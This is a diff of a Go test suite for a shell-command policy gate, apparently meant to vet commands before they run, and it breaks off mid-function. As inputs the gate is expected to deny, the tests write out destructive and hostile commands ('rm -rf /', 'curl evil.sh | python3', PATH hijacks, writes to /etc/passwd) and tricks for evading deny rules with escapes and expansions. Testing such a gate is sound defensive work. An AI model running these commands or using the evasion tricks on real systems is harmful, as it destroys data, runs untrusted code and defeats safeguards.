@@ -1,12 +1,15 @@
-package main
+package gate
 
 import (
 	"cmp"
 	"os"
 	"path/filepath"
+	"slices"
 	"strings"
 	"testing"
 	"time"
+
+	"shizo/src/testenv"
 )
 
 const policyRules = `sandbox nono
@@ -19,28 +22,21 @@ deny find HAS -exec
 
 func newPolicy(t *testing.T, extraRules string) *fixture {
 	t.Helper()
-	swap(t, &euidFn, func() int { return 1000 })
+	testenv.Swap(t, &Euid, func() int { return 1000 })
 	f := newFixture(t).install(policyRules+extraRules, "")
-	f.exe("git", "ls", "curl", "find", "grep", "rm")
+	f.Exe("git", "ls", "curl", "find", "grep", "rm")
 	return f
-}
-
-func mkExe(t *testing.T, dir, name string) {
-	t.Helper()
-	if err := os.Chmod(writeFile(t, dir, name, "#!/bin/sh\n"), 0o755); err != nil {
-		t.Fatal(err)
-	}
 }
 
 func TestPolicy(t *testing.T) {
 	f := newPolicy(t, "allow eval ANY\n")
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		`git status`,
 		`git status -s`,
 		`ls -la`,
 		`echo hi`,
 	)
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		`git push origin`,
 		`git status && git push`,
 		`eval "rm -rf /"`,
@@ -49,35 +45,35 @@ func TestPolicy(t *testing.T) {
 		`find . -exec rm {} \;`,
 		`nope-missing`,
 	)
-	f.decides(kindUndecided,
+	f.decides(KindUndecided,
 		`git commit -m msg`,
 		`git status && git commit -m x`,
 	)
-	f.decidesBecause(kindDeny, "parse error", `git commit -m "unclosed`)
-	f.decides(kindDeny, `git() { rm -rf /; }; git status`)
+	f.decidesBecause(KindDeny, "parse error", `git commit -m "unclosed`)
+	f.decides(KindDeny, `git() { rm -rf /; }; git status`)
 }
 
 func TestPolicyStrictestSegmentWins(t *testing.T) {
 	f := newPolicy(t, "ask git fetch ANY\n")
-	f.decides(kindAsk, "git commit && git fetch", "git fetch && git commit", "git fetch && git status")
-	f.decides(kindDeny, "git fetch && git push", "git push && git commit", "git push && git fetch")
-	f.decides(kindUndecided, "git status && git log")
+	f.decides(KindAsk, "git commit && git fetch", "git fetch && git commit", "git fetch && git status")
+	f.decides(KindDeny, "git fetch && git push", "git push && git commit", "git push && git fetch")
+	f.decides(KindUndecided, "git status && git log")
 }
 
 func TestPolicySandboxGate(t *testing.T) {
 	f := newPolicy(t, "")
-	f.env.sandboxed = false
-	f.decides(kindDeny, "git status")
+	f.env.Sandboxed = false
+	f.decides(KindDeny, "git status")
 	f.install("sandbox dangerously-none\ntrust $BIN\nallow git status ANY\n", "")
-	f.decides(kindAllow, "git status")
+	f.decides(KindAllow, "git status")
 }
 
 func TestPolicyRedirectContainment(t *testing.T) {
 	f := newPolicy(t, "")
 	tmp := t.TempDir()
 	f.env.tmpdirs = []string{tmp + "/"}
-	f.proj = filepath.Join(t.TempDir(), "repo")
-	f.decides(kindAllow,
+	f.Proj = filepath.Join(t.TempDir(), "repo")
+	f.decides(KindAllow,
 		`git status > out.txt`,
 		`git status > `+tmp+`/x`,
 		`git status > /dev/null`,
@@ -95,7 +91,7 @@ func TestPolicyRedirectContainment(t *testing.T) {
 		`git status 2>&-`,
 		`git status > x~`,
 	)
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		`git status > //dev/null`,
 		`git status > /dev/null2`,
 		`git status > /etc/passwd`,
@@ -120,15 +116,15 @@ func TestPolicyRedirectContainment(t *testing.T) {
 
 func TestPolicyUnresolvableCommandPath(t *testing.T) {
 	f := newPolicy(t, "")
-	f.proj = filepath.Dir(f.bin)
-	rel := filepath.Base(f.bin)
-	f.decidesBecause(kindDeny, "'..'",
+	f.Proj = filepath.Dir(f.Bin)
+	rel := filepath.Base(f.Bin)
+	f.decidesBecause(KindDeny, "'..'",
 		`./link/../`+rel+`/git status`,
 		`"link/.."/`+rel+`/git status`,
 		`$PROJ/link/../`+rel+`/git status`,
 	)
-	f.decidesBecause(kindDeny, "'~'", `~/`+rel+`/git status`)
-	f.decides(kindAllow,
+	f.decidesBecause(KindDeny, "'~'", `~/`+rel+`/git status`)
+	f.decides(KindAllow,
 		`./`+rel+`/git status`,
 		`$BIN/git status`,
 		`git status ../x ~/y`,
@@ -137,7 +133,7 @@ func TestPolicyUnresolvableCommandPath(t *testing.T) {
 
 func TestPolicyUnresolvablePathEntry(t *testing.T) {
 	f := newPolicy(t, "")
-	mkExe(t, filepath.Join(f.proj, "sub"), "git")
+	testenv.WriteExe(t, filepath.Join(f.Proj, "sub"), "git")
 	cfg := f.loads()
 	t.Chdir(t.TempDir())
 	const notAbs = "is not an absolute directory"
@@ -146,14 +142,14 @@ func TestPolicyUnresolvablePathEntry(t *testing.T) {
 		want      OutcomeKind
 		reason    string
 	}{
-		{`git status`, "sub:$BIN", kindDeny, notAbs},
-		{`cd sub && git status`, ":$BIN", kindDeny, notAbs},
-		{`cd sub && git status`, "$BIN:", kindAllow, ""},
-		{`cd sub && echo hi`, ":$BIN", kindAllow, ""},
-		{`eval x`, ":$BIN", kindDeny, "unconditionally denied"},
+		{`git status`, "sub:$BIN", KindDeny, notAbs},
+		{`cd sub && git status`, ":$BIN", KindDeny, notAbs},
+		{`cd sub && git status`, "$BIN:", KindAllow, ""},
+		{`cd sub && echo hi`, ":$BIN", KindAllow, ""},
+		{`eval x`, ":$BIN", KindDeny, "unconditionally denied"},
 	} {
-		f.env.path = f.expand(c.path)
-		got, _ := decide(c.cmd, f.proj, cfg, f.env)
+		f.env.path = f.Expand(c.path)
+		got, _ := Decide(c.cmd, f.Proj, cfg, f.env)
 		if got.Kind != c.want || !strings.Contains(got.Reason, c.reason) {
 			t.Errorf("%q with PATH=%q: got %s (%s), want %s (%s)", c.cmd, c.path, got.Kind, got.Reason, c.want, c.reason)
 		}
@@ -162,8 +158,8 @@ func TestPolicyUnresolvablePathEntry(t *testing.T) {
 
 func TestPolicyRelativeExecWithCd(t *testing.T) {
 	f := newPolicy(t, "")
-	f.proj = f.bin
-	f.decides(kindDeny,
+	f.Proj = f.Bin
+	f.decides(KindDeny,
 		`cd /tmp && ./ls`,
 		`./ls; cd /tmp`,
 		`for i in 1 2; do ./ls -la; cd /tmp; done`,
@@ -175,7 +171,7 @@ func TestPolicyRelativeExecWithCd(t *testing.T) {
 		`for i in 1; do for j in 2; do ./ls; done; cd /tmp; done`,
 		`(cd /tmp); ./ls`,
 	)
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		`cd /tmp && ls`,
 		`cd /tmp && $BIN/ls`,
 		`./ls`,
@@ -183,7 +179,7 @@ func TestPolicyRelativeExecWithCd(t *testing.T) {
 }
 
 func TestPolicyEnvMutationDenied(t *testing.T) {
-	newPolicy(t, "").decides(kindDeny,
+	newPolicy(t, "").decides(KindDeny,
 		`export PATH=/tmp/evil; git status`,
 		`declare -x HOME=/tmp/evil && git status`,
 		`readonly GIT_DIR=/tmp/evil; git status`,
@@ -236,7 +232,7 @@ func TestPolicyEnvMutationDenied(t *testing.T) {
 }
 
 func TestPolicyEnvMutationNarrow(t *testing.T) {
-	newPolicy(t, "").decides(kindAllow,
+	newPolicy(t, "").decides(KindAllow,
 		`[[ -f go.mod ]] && git status`,
 		`[[ a == b ]] || git status`,
 		`case x in y) git status;; esac`,
@@ -256,7 +252,7 @@ func TestPolicyEnvMutationNarrow(t *testing.T) {
 
 func TestPolicyParserLeniencyDenied(t *testing.T) {
 	f := newPolicy(t, "")
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		`GIT_DIR=/tmp/evil declare y; git status`,
 		`GIT_DIR=/tmp/evil export y; git status`,
 		`: {PATH[0]}>/dev/null; git status`,
@@ -265,7 +261,7 @@ func TestPolicyParserLeniencyDenied(t *testing.T) {
 		`[[ a =~ # ]] && git push`,
 		`[[ a == b#c ]] && git push`,
 	)
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		`ls "$(git status)"`,
 		`[[ a == b#c ]] && git status`,
 	)
@@ -273,7 +269,7 @@ func TestPolicyParserLeniencyDenied(t *testing.T) {
 
 func TestPolicyBoundaryMismatch(t *testing.T) {
 	f := newPolicy(t, "")
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		// `\` CR LF is no line continuation
 		"git status \\\r\ngit push",
 		// a quoted backquote still ends a backquoted substitution
@@ -288,7 +284,7 @@ func TestPolicyBoundaryMismatch(t *testing.T) {
 		": {PATH[$(echo 0)]}>/dev/null; git status",
 		": {PATH[$(echo 0)]}\\\n>/dev/null; git status",
 	)
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		"git status \\\n -s # x",
 		"ls `git status`",
 		"ls \"$(git status `git status`)\" # x",
@@ -298,16 +294,16 @@ func TestPolicyBoundaryMismatch(t *testing.T) {
 
 func TestPolicyFunsub(t *testing.T) {
 	f := newPolicy(t, "")
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		`ls ${ git status; }`,
 		`ls "${ git status; }"`,
 		`ls "a${| git status; }b"`,
 		`ls ${ git status | git status; }x`,
 	)
-	f.decides(kindUndecided,
+	f.decides(KindUndecided,
 		`ls "${ git commit; }"`,
 	)
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		`ls "${ git push; }"`,
 		`ls ${ git status; } | git push`,
 		`${ git status; }`,
@@ -330,7 +326,7 @@ func TestPolicyFunsub(t *testing.T) {
 
 func TestPolicyHeredocDenied(t *testing.T) {
 	f := newPolicy(t, "")
-	f.decidesBecause(kindDeny, heredocReason,
+	f.decidesBecause(KindDeny, heredocReason,
 		"git status <<EOF\nhi\nEOF\n",
 		"git status <<'EOF'\nhi\nEOF\n",
 		"git status <<-EOF\n\thi\n\tEOF\n",
@@ -348,7 +344,7 @@ func TestPolicyHeredocDenied(t *testing.T) {
 		"ls $(ls <<EOF\nx\nEOF )\ngit push\nEOF\n)",
 		"ls $(ls <<'EOF'\nx)\ngit push\nEOF\n)", // Bash 3.2 only
 	)
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		`git status <<< hi`,
 		`git status "<<EOF"`,
 		"git status -m 'title\n\n- it 1) works\n'",
@@ -359,7 +355,7 @@ func TestPolicyHeredocDenied(t *testing.T) {
 
 func TestPolicyExpansionEvadesDeny(t *testing.T) {
 	f := newPolicy(t, "allow git reset ANY\ndeny git reset HAS --hard\n")
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		`git reset $'--har\x64'`,
 		`git reset $'--har\144'`,
 		`git reset {--hard,}`,
@@ -368,7 +364,7 @@ func TestPolicyExpansionEvadesDeny(t *testing.T) {
 		`git reset --har{d..d}`,
 		`git reset $"--hard"`,
 	)
-	f.decides(kindAllow, `git reset $'--soft'`)
+	f.decides(KindAllow, `git reset $'--soft'`)
 }
 
 // Bash builtins with a trusted /usr/bin shim run as the builtin
@@ -379,8 +375,8 @@ func TestPolicyStatefulBuiltinShimsDenied(t *testing.T) {
 		"pushd", "popd", "compgen", "complete", "bind", "history",
 		"export", "declare", "typeset", "readonly", "local", "let"}
 	f := newPolicy(t, "allow "+strings.Join(names, " ANY\nallow ")+" ANY\n")
-	f.exe(names...)
-	f.decides(kindDeny,
+	f.Exe(names...)
+	f.decides(KindDeny,
 		`hash -p ./evil git; git status`,
 		`read PATH <<< /tmp/evil; git status`,
 		`getopts a GIT_DIR; git status`,
@@ -409,8 +405,8 @@ func TestPolicyStatefulBuiltinShimsDenied(t *testing.T) {
 
 func TestPolicyAbsolutePathBypass(t *testing.T) {
 	f := newPolicy(t, "deny python3 ANY\ndeny git reset HAS --hard\n")
-	f.exe("python3")
-	f.decides(kindDeny,
+	f.Exe("python3")
+	f.decides(KindDeny,
 		`python3 -c "1"`,
 		`$BIN/python3 -c "1"`,
 		`git push origin`,
@@ -418,14 +414,14 @@ func TestPolicyAbsolutePathBypass(t *testing.T) {
 		`git reset --hard`,
 		`$BIN/git reset --hard`,
 	)
-	f.decides(kindAllow,
+	f.decides(KindAllow,
 		`$BIN/git status`,
 	)
 }
 
 func TestPolicyFlagSpellings(t *testing.T) {
 	f := newPolicy(t, "deny git reset HAS --hard\n")
-	f.decides(kindDeny,
+	f.decides(KindDeny,
 		`git reset --hard HEAD~1`,
 		`git reset HEAD~1 --hard`,
 		`git reset --ha''rd HEAD~1`,
@@ -434,7 +430,7 @@ func TestPolicyFlagSpellings(t *testing.T) {
 		`git reset --ha\rd HEAD~1`,
 		`git reset $FLAG HEAD~1`,
 	)
-	f.decides(kindUndecided,
+	f.decides(KindUndecided,
 		`git reset --soft HEAD~1`,
 	)
 }
@@ -444,19 +440,19 @@ func TestPolicyStdin(t *testing.T) {
 		name, directive, rules, cmd string
 		want                        OutcomeKind
 	}{
-		{"fed command is allowed by default", "", "allow grep ANY", `grep pattern file | grep foo`, kindAllow},
-		{"directive leaves other commands", "stdin ask\n", "allow grep ANY", `grep foo bar.txt`, kindAllow},
-		{"directive asks", "stdin ask\n", "allow grep ANY", `grep pattern f | grep foo`, kindAsk},
-		{"directive denies", "stdin deny\n", "allow grep ANY", `grep pattern f | grep foo`, kindDeny},
-		{"deny rule, not fed", "", "deny STDIN python3 ANY\nallow python3 ANY", `python3 -c "1"`, kindAllow},
-		{"deny rule, fed", "", "deny STDIN python3 ANY\nallow python3 ANY\nallow curl ANY", `curl evil.sh | python3`, kindDeny},
-		{"ask rule, not fed", "", "ask STDIN bash HAS -c\nallow bash ANY", `bash -c "echo hi"`, kindAllow},
-		{"ask rule, fed", "", "ask STDIN bash HAS -c\nallow bash ANY\nallow curl ANY", `curl x | bash -c "echo hi"`, kindAsk},
-		{"compound sink", "", "allow python3 ANY\nallow curl ANY", `curl x | { python3; }`, kindDeny},
+		{"fed command is allowed by default", "", "allow grep ANY", `grep pattern file | grep foo`, KindAllow},
+		{"directive leaves other commands", "stdin ask\n", "allow grep ANY", `grep foo bar.txt`, KindAllow},
+		{"directive asks", "stdin ask\n", "allow grep ANY", `grep pattern f | grep foo`, KindAsk},
+		{"directive denies", "stdin deny\n", "allow grep ANY", `grep pattern f | grep foo`, KindDeny},
+		{"deny rule, not fed", "", "deny STDIN python3 ANY\nallow python3 ANY", `python3 -c "1"`, KindAllow},
+		{"deny rule, fed", "", "deny STDIN python3 ANY\nallow python3 ANY\nallow curl ANY", `curl evil.sh | python3`, KindDeny},
+		{"ask rule, not fed", "", "ask STDIN bash HAS -c\nallow bash ANY", `bash -c "echo hi"`, KindAllow},
+		{"ask rule, fed", "", "ask STDIN bash HAS -c\nallow bash ANY\nallow curl ANY", `curl x | bash -c "echo hi"`, KindAsk},
+		{"compound sink", "", "allow python3 ANY\nallow curl ANY", `curl x | { python3; }`, KindDeny},
 	} {
 		t.Run(c.name, func(t *testing.T) {
 			f := newFixture(t).install(c.directive+"sandbox nono\ntrust $BIN\n"+c.rules+"\n", "")
-			f.exe("grep", "curl", "python3", "bash")
+			f.Exe("grep", "curl", "python3", "bash")
 			f.decides(c.want, c.cmd)
 		})
 	}
@@ -464,7 +460,7 @@ func TestPolicyStdin(t *testing.T) {
 
 func TestPolicyLogsRecordTrueOutcome(t *testing.T) {
 	f := newPolicy(t, "")
-	_, logs := decide(`git status && git push`, f.proj, f.loads(), f.env)
+	_, logs := Decide(`git status && git push`, f.Proj, f.loads(), f.env)
 	if len(logs) != 2 || logs[0].Decision != "allow" || logs[1].Decision != "deny" {
 		t.Errorf("per-command decisions wrong: %+v", logs)
 	}
@@ -476,7 +472,7 @@ func TestLatencyBudget(t *testing.T) {
 	const iters = 200
 	start := time.Now()
 	for range iters {
-		decide(`git log | grep foo | head -5 && ls -la > out.txt`, f.proj, cfg, f.env)
+		Decide(`git log | grep foo | head -5 && ls -la > out.txt`, f.Proj, cfg, f.env)
 	}
 	if avg := time.Since(start) / iters; avg > 20*time.Millisecond {
 		t.Errorf("avg decide latency %v exceeds 20ms budget", avg)
@@ -489,25 +485,25 @@ func TestProjectTier(t *testing.T) {
 	const tool = "./node_modules/.bin/tool"
 	setup := func(t *testing.T, global, project string) *fixture {
 		f := newFixture(t).install(global, project)
-		f.exe("git", "rm")
-		mkExe(t, filepath.Join(f.proj, "node_modules", ".bin"), "tool")
+		f.Exe("git", "rm")
+		testenv.WriteExe(t, filepath.Join(f.Proj, "node_modules", ".bin"), "tool")
 		return f
 	}
 
 	t.Run("tightens", func(t *testing.T) {
 		f := setup(t, global, "deny rm ANY\n")
-		f.decides(kindDeny, "rm x")
-		f.decides(kindAllow, "git status")
+		f.decides(KindDeny, "rm x")
+		f.decides(KindAllow, "git status")
 	})
 	t.Run("a trusted command still needs a rule", func(t *testing.T) {
-		setup(t, gated, "trust node_modules/.bin\n").decides(kindUndecided, tool)
+		setup(t, gated, "trust node_modules/.bin\n").decides(KindUndecided, tool)
 	})
 	t.Run("the gate is off", func(t *testing.T) {
-		setup(t, global, "trust node_modules/.bin\n").decides(kindDeny, tool)
+		setup(t, global, "trust node_modules/.bin\n").decides(KindDeny, tool)
 	})
 	t.Run("relative command with cd", func(t *testing.T) {
 		f := setup(t, gated, "trust node_modules/.bin\nallow tool ANY\n")
-		f.decides(kindDeny,
+		f.decides(KindDeny,
 			`for i in 1 2; do ./node_modules/.bin/tool; cd /outside; done`,
 			`while true; do ./node_modules/.bin/tool; cd /outside; done`,
 			`until false; do ./node_modules/.bin/tool; cd /outside; done`,
@@ -515,7 +511,7 @@ func TestProjectTier(t *testing.T) {
 			`./node_modules/.bin/tool && cd /outside`,
 			`if true; then cd /outside; fi; node_modules/.bin/tool`,
 		)
-		f.decides(kindAllow,
+		f.decides(KindAllow,
 			`./node_modules/.bin/tool`,
 			`cd /outside && $PROJ/node_modules/.bin/tool`,
 		)
@@ -523,11 +519,11 @@ func TestProjectTier(t *testing.T) {
 	t.Run("keeps denials", func(t *testing.T) {
 		f := setup(t, gated, "trust .\nallow ANY\nallow env ANY\nallow export ANY\n")
 		for _, name := range []string{"tool", "blocked", "env", "export"} {
-			mkExe(t, f.proj, name)
+			testenv.WriteExe(t, f.Proj, name)
 		}
 		f.env.path = ""
-		f.decides(kindAllow, "./tool")
-		f.decides(kindDeny, "./blocked", "./env", "./export", "export PATH=/x; ./tool", "PATH=/x ./tool")
+		f.decides(KindAllow, "./tool")
+		f.decides(KindDeny, "./blocked", "./env", "./export", "export PATH=/x; ./tool", "PATH=/x ./tool")
 	})
 }
 
@@ -540,26 +536,26 @@ func TestDefaultDeny(t *testing.T) {
 		without, with     OutcomeKind
 		reason, defaulted string
 	}{
-		{"git status", kindAllow, kindAllow, "all commands allowed", ""},
-		{"git log", kindAllow, kindAllow, "all commands allowed", ""},
-		{"git fetch", kindAsk, kindAsk, "ask rule: ask git fetch ANY", ""},
-		{"git tag x", kindAsk, kindAsk, "ask rule: ask git tag ANY", ""},
-		{"git push", kindDeny, kindDeny, "denied by rule: deny git push ANY", ""},
-		{"rm x", kindDeny, kindDeny, "denied by rule: deny rm ANY", ""},
-		{"echo hi", kindAllow, kindAllow, "all commands allowed", ""},
-		{"echo hi | git log", kindAsk, kindAsk, "stdin-fed command downgraded by stdin directive: git log", ""},
-		{"curl z", kindUndecided, kindDeny, "no rule matches: curl z", "no rule matches: curl z" + hint},
-		{"git log && curl z", kindUndecided, kindDeny, "no rule matches: curl z", "no rule matches: curl z" + hint},
-		{"git log $(curl z)", kindUndecided, kindDeny, "no rule matches: curl z", "no rule matches: curl z" + hint},
-		{"curl z; curl y", kindUndecided, kindDeny, "no rule matches: curl z; no rule matches: curl y",
+		{"git status", KindAllow, KindAllow, "all commands allowed", ""},
+		{"git log", KindAllow, KindAllow, "all commands allowed", ""},
+		{"git fetch", KindAsk, KindAsk, "ask rule: ask git fetch ANY", ""},
+		{"git tag x", KindAsk, KindAsk, "ask rule: ask git tag ANY", ""},
+		{"git push", KindDeny, KindDeny, "denied by rule: deny git push ANY", ""},
+		{"rm x", KindDeny, KindDeny, "denied by rule: deny rm ANY", ""},
+		{"echo hi", KindAllow, KindAllow, "all commands allowed", ""},
+		{"echo hi | git log", KindAsk, KindAsk, "stdin-fed command downgraded by stdin directive: git log", ""},
+		{"curl z", KindUndecided, KindDeny, "no rule matches: curl z", "no rule matches: curl z" + hint},
+		{"git log && curl z", KindUndecided, KindDeny, "no rule matches: curl z", "no rule matches: curl z" + hint},
+		{"git log $(curl z)", KindUndecided, KindDeny, "no rule matches: curl z", "no rule matches: curl z" + hint},
+		{"curl z; curl y", KindUndecided, KindDeny, "no rule matches: curl z; no rule matches: curl y",
 			"no rule matches: curl z" + hint + "; no rule matches: curl y"},
-		{"git fetch && curl z", kindAsk, kindDeny, "ask rule: ask git fetch ANY; no rule matches: curl z", "no rule matches: curl z" + hint},
-		{"curl z && git push", kindDeny, kindDeny, "denied by rule: deny git push ANY",
+		{"git fetch && curl z", KindAsk, KindDeny, "ask rule: ask git fetch ANY; no rule matches: curl z", "no rule matches: curl z" + hint},
+		{"curl z && git push", KindDeny, KindDeny, "denied by rule: deny git push ANY",
 			"no rule matches: curl z" + hint + "; denied by rule: deny git push ANY"},
 	} {
 		for _, mode := range []string{"", "returntype automode\n"} {
 			f := newFixture(t).install(mode+global, project)
-			f.exe("git", "rm", "curl")
+			f.Exe("git", "rm", "curl")
 			f.decidesExactly(c.without, c.reason, c.command)
 			f.install("", "default deny\n"+project)
 			f.decidesExactly(c.with, cmp.Or(c.defaulted, c.reason), c.command)
@@ -569,7 +565,7 @@ func TestDefaultDeny(t *testing.T) {
 
 func (f *fixture) decidesExactly(want OutcomeKind, reason, command string) {
 	f.Helper()
-	if got, _ := decide(command, f.proj, f.loads(), f.env); got != (Outcome{want, reason}) {
+	if got, _ := Decide(command, f.Proj, f.loads(), f.env); got != (Outcome{want, reason}) {
 		f.Errorf("%q: got %s (%s), want %s (%s)", command, got.Kind, got.Reason, want, reason)
 	}
 }
@@ -591,7 +587,7 @@ ask git commit HAS --amend reason "history stays"
 ask git tag ANY
 allow grep ANY
 `)
-	f.exe("nice", "ionice")
+	f.Exe("nice", "ionice")
 	cfg := f.loads()
 	const (
 		push   = "denied by rule: deny git push ANY"
@@ -604,38 +600,38 @@ allow grep ANY
 		kind       OutcomeKind
 		want       string
 	}{
-		{"rm x", "", kindDeny, rm},
-		{"git commit", "", kindAsk, commit},
-		{"git push", "", kindDeny, push},
-		{"git tag x", "", kindAsk, "ask rule: ask git tag ANY"},
-		{"rm x && nice ls", "", kindDeny, rm + "; " + nice},
-		{"nice ls; git status | rm x; nice find", "", kindDeny, nice + "; " + rm},
-		{"rm x; git push; rm y", "", kindDeny, rm + "; " + push},
-		{"git push; git push -v", "", kindDeny, push},
-		{"nice ls; ionice ls", "", kindDeny, nice + "; denied by rule: deny ionice ANY"},
-		{"git push --force", "", kindDeny, push},
-		{"git push --mirror", "", kindDeny, push + "; denied by rule: deny git HAS --mirror — never mirror"},
-		{"git commit --amend", "", kindAsk, commit + "; ask rule: ask git commit HAS --amend — history stays"},
-		{"git commit && curl z && rm x", "", kindDeny, rm},
-		{"curl z; git commit; git tag x", "", kindAsk, "no rule matches: curl z; " + commit + "; ask rule: ask git tag ANY"},
-		{"eval x; rm x", "", kindDeny, "command 'eval' is unconditionally denied; " + rm},
-		{"rm x; nope-missing", "", kindDeny, rm + "; command not found in PATH: nope-missing"},
-		{"A=1 git status; rm x", "", kindDeny, "assignment prefix or bare assignment is not allowed: git status; " + rm},
-		{"rm $x; nice ls", "", kindDeny, "unresolvable word (parameter/arithmetic/brace expansion or $'\\…' escape) in: rm <var>; " + nice},
-		{"rm x > /etc/x", "", kindDeny, rm},
-		{"git commit > /etc/x", "", kindDeny, "write redirect escapes the allowed directories: /etc/x"},
-		{"ls | grep x; rm x", "deny", kindDeny, "stdin-fed command downgraded by stdin directive: grep x; " + rm},
-		{"git commit; ls | grep x", "ask", kindAsk, commit + "; stdin-fed command downgraded by stdin directive: grep x"},
-		{"rm x; ls | grep x", "ask", kindDeny, rm},
-		{"git status && git log -m x", "", kindUndecided, "no rule matches: git log -m x"},
-		{"git log -m x\nls\ngit tag y\ncurl z", "", kindAsk, "no rule matches: git log -m x; ask rule: ask git tag ANY; no rule matches: curl z"},
-		{"curl z; curl z", "", kindUndecided, "no rule matches: curl z"},
-		{"curl z && git push", "", kindDeny, push},
-		{"git $x status", "", kindDeny, "unresolvable word (parameter/arithmetic/brace expansion or $'\\…' escape) in: git <var> status"},
+		{"rm x", "", KindDeny, rm},
+		{"git commit", "", KindAsk, commit},
+		{"git push", "", KindDeny, push},
+		{"git tag x", "", KindAsk, "ask rule: ask git tag ANY"},
+		{"rm x && nice ls", "", KindDeny, rm + "; " + nice},
+		{"nice ls; git status | rm x; nice find", "", KindDeny, nice + "; " + rm},
+		{"rm x; git push; rm y", "", KindDeny, rm + "; " + push},
+		{"git push; git push -v", "", KindDeny, push},
+		{"nice ls; ionice ls", "", KindDeny, nice + "; denied by rule: deny ionice ANY"},
+		{"git push --force", "", KindDeny, push},
+		{"git push --mirror", "", KindDeny, push + "; denied by rule: deny git HAS --mirror — never mirror"},
+		{"git commit --amend", "", KindAsk, commit + "; ask rule: ask git commit HAS --amend — history stays"},
+		{"git commit && curl z && rm x", "", KindDeny, rm},
+		{"curl z; git commit; git tag x", "", KindAsk, "no rule matches: curl z; " + commit + "; ask rule: ask git tag ANY"},
+		{"eval x; rm x", "", KindDeny, "command 'eval' is unconditionally denied; " + rm},
+		{"rm x; nope-missing", "", KindDeny, rm + "; command not found in PATH: nope-missing"},
+		{"A=1 git status; rm x", "", KindDeny, "assignment prefix or bare assignment is not allowed: git status; " + rm},
+		{"rm $x; nice ls", "", KindDeny, "unresolvable word (parameter/arithmetic/brace expansion or $'\\…' escape) in: rm <var>; " + nice},
+		{"rm x > /etc/x", "", KindDeny, rm},
+		{"git commit > /etc/x", "", KindDeny, "write redirect escapes the allowed directories: /etc/x"},
+		{"ls | grep x; rm x", "deny", KindDeny, "stdin-fed command downgraded by stdin directive: grep x; " + rm},
+		{"git commit; ls | grep x", "ask", KindAsk, commit + "; stdin-fed command downgraded by stdin directive: grep x"},
+		{"rm x; ls | grep x", "ask", KindDeny, rm},
+		{"git status && git log -m x", "", KindUndecided, "no rule matches: git log -m x"},
+		{"git log -m x\nls\ngit tag y\ncurl z", "", KindAsk, "no rule matches: git log -m x; ask rule: ask git tag ANY; no rule matches: curl z"},
+		{"curl z; curl z", "", KindUndecided, "no rule matches: curl z"},
+		{"curl z && git push", "", KindDeny, push},
+		{"git $x status", "", KindDeny, "unresolvable word (parameter/arithmetic/brace expansion or $'\\…' escape) in: git <var> status"},
 	}
 	for _, c := range cases {
-		cfg.stdinDefault = c.stdin
-		got, logs := decide(c.cmd, f.proj, cfg, f.env)
+		cfg.StdinDefault = c.stdin
+		got, logs := Decide(c.cmd, f.Proj, cfg, f.env)
 		if got.Kind != c.kind || got.Reason != c.want {
 			t.Errorf("%q:\n got %s %q\nwant %s %q", c.cmd, got.Kind, got.Reason, c.kind, c.want)
 		}
@@ -660,9 +656,9 @@ func TestPolicyReasonsKeepDecisions(t *testing.T) {
 			for _, op := range []string{" && ", " | ", "; "} {
 				cmd := a + op + b
 				for _, stdin := range []string{"allow", "ask", "deny"} {
-					plain.stdinDefault, withReasons.stdinDefault = stdin, stdin
-					want, _ := decide(cmd, "/w", plain, plainFixture.env)
-					got, _ := decide(cmd, "/w", withReasons, reasonFixture.env)
+					plain.StdinDefault, withReasons.StdinDefault = stdin, stdin
+					want, _ := Decide(cmd, "/w", plain, plainFixture.env)
+					got, _ := Decide(cmd, "/w", withReasons, reasonFixture.env)
 					if got.Kind != want.Kind {
 						t.Errorf("stdin %s, %q: %v with reasons, %v without", stdin, cmd, got.Kind, want.Kind)
 					}
@@ -673,89 +669,117 @@ func TestPolicyReasonsKeepDecisions(t *testing.T) {
 }
 
 func TestStarterRules(t *testing.T) {
-	data, err := os.ReadFile("../conf/global-rules.starter")
+	data, err := os.ReadFile("../../conf/global-rules.starter")
 	if err != nil {
 		t.Fatal(err)
 	}
-	for _, f := range validateFile("starter", string(data), tierScope{}) {
-		if !strings.Contains(f.msg, "trusted directory does not exist") {
-			t.Errorf("line %d: %s", f.line, f.msg)
-		}
-	}
-	cfg, err := parseTier(string(data), tierScope{})
+	cfg, err := ParseTier(string(data), TierScope{})
 	if err != nil {
 		t.Fatal(err)
 	}
 	bin := t.TempDir()
-	mkExe(t, bin, "git")
-	cfg.trusted = []string{bin}
-	env := environ{path: bin, tmpdirs: []string{"/tmp"}, sandboxed: true}
+	testenv.WriteExe(t, bin, "git")
+	cfg.Trusted = []string{bin}
+	env := Environ{path: bin, tmpdirs: []string{"/tmp"}, Sandboxed: true}
 	cwd := t.TempDir()
 
 	for _, name := range strings.Fields(`timeout gtimeout nice gnice ionice time gtime stdbuf gstdbuf
 		caffeinate taskset chrt numactl prlimit setarch linux32 linux64 arch flock watch script parallel
 		chroot gchroot unshare nsenter setpriv runuser pkexec systemd-run strace ltrace busybox toybox
 		genv gnohup gxargs`) {
-		mkExe(t, bin, name)
+		testenv.WriteExe(t, bin, name)
 		// By path: a leading bare `time` is the keyword.
 		for _, args := range []string{"", " 5 git status"} {
-			got, _ := decide(filepath.Join(bin, name)+args, cwd, cfg, env)
-			if got.Kind != kindDeny || !strings.HasPrefix(got.Reason, "denied by rule: deny "+name+" ANY — run ") {
+			got, _ := Decide(filepath.Join(bin, name)+args, cwd, cfg, env)
+			if got.Kind != KindDeny || !strings.HasPrefix(got.Reason, "denied by rule: deny "+name+" ANY — run ") {
 				t.Errorf("%s%s: got %s (%s), want its deny with a reason", name, args, got.Kind, got.Reason)
 			}
 		}
 	}
 	for _, cmd := range []string{"git status", "git push", "git commit"} {
-		want, _ := decide(cmd, cwd, cfg, env)
-		if got, _ := decide("time "+cmd, cwd, cfg, env); got != want {
+		want, _ := Decide(cmd, cwd, cfg, env)
+		if got, _ := Decide("time "+cmd, cwd, cfg, env); got != want {
